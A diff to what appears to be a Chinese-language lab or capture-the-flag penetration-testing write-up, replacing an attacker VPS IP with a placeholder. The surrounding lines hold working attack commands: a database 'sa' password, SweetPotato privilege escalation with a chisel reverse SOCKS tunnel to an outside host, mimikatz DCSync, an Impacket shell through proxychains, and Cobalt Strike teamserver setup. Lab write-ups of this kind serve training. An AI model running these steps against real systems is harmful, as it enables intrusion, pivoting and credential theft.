@@ -193,7 +193,7 @@ MSSQL 172.22.8.18:1433 sa 1qaz!QAZ
 根据刚才的提示，继续上 chisel 代理一下
 
 ```python
-C:/Users/Public/SweetPotato.exe -a "C:/Users/Public/chisel.exe client 43.134.9.57:8000 R:0.0.0.0:1080:socks"
+C:/Users/Public/SweetPotato.exe -a "C:/Users/Public/chisel.exe client <VPS_IP>:8000 R:0.0.0.0:1080:socks"
 ```
 
 ![](https://cdn.nlark.com/yuque/0/2025/png/42994824/1754288437946-4d4dba5e-4b91-46a0-957c-5896d48b4ee3.png)
@@ -382,7 +382,7 @@ shell C:\\Users\\Aldrich\\Desktop\\mimikatz.exe "privilege::debug" "lsadump::dcs
 [proxychains] DLL init: proxychains-ng 4.17
 Impacket v0.12.0 - Copyright Fortra, LLC and its affiliated companies 
 
-[proxychains] Strict chain  ...  43.134.9.57:1088  ...  172.22.8.15:445  ...  OK
+[proxychains] Strict chain  ...  <VPS_IP>:1088  ...  172.22.8.15:445  ...  OK
 [!] Launching semi-interactive shell - Careful what you execute
 C:\Windows\system32>type C:\Users\Administrator\flag\flag03.txt
  _________               __    _                  _    
@@ -426,8 +426,8 @@ sudo apt install openjdk-11-jdk
 配置 server
 
 ```python
-43.134.9.57
-./teamserver 43.134.9.57 pass
+<VPS_IP>
+./teamserver <VPS_IP> pass
 ```
 
 ![](https://cdn.nlark.com/yuque/0/2025/png/42994824/1754279183471-d89e859e-7d38-4531-b0c0-15f222fffc8c.png)
